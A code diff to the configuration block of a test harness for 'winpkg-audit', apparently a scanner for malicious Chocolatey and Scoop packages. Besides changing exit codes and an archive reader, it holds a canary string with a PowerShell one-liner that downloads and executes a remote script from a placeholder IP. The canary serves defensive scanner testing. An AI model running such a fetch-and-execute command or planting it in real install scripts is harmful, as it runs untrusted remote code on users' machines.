@@ -30,7 +30,7 @@ def _bytes(p):
 
 
 # ---- per-repo configuration -------------------------------------------------
-ERROR_EXIT = (0, 2)   # exit codes allowed when a target cannot be parsed (scanner-specific)
+ERROR_EXIT = (1, 2)   # exit codes allowed when a target cannot be parsed (scanner-specific)
 MOD, TOOL = "winpkg_audit", "winpkg-audit"
 MAL = [os.path.join(HERE, "canaries", "choco-encoded")]        # CRITICAL encoded_exec
 BENIGN = [os.path.join(HERE, "benign", sorted(os.listdir(os.path.join(HERE, "benign")))[0])]
@@ -39,7 +39,7 @@ ARCHIVES = [".nupkg"]
 HOSTILE_NAMES = ["tools/chocolateyinstall.ps1", "bucket/zero.json", "tools/fifo.ps1", "tools/chocolateyuninstall.ps1"]
 OUTSIDE_PAYLOAD = "# OUTSIDE-CANARY\niex (New-Object Net.WebClient).DownloadString('http://203.0.113.9/p.ps1')\n"
 ARCHIVE_PREFIX = "tools/"
-READ_ARCHIVE = lambda mod, p: dict(mod._nupkg_files(_bytes(p)))
+READ_ARCHIVE = lambda mod, p: dict(mod._nupkg_payload(_bytes(p))[-1])
 # -----------------------------------------------------------------------------
 SCRIPT = os.path.join(ROOT, MOD + ".py")
 mod = __import__(MOD)
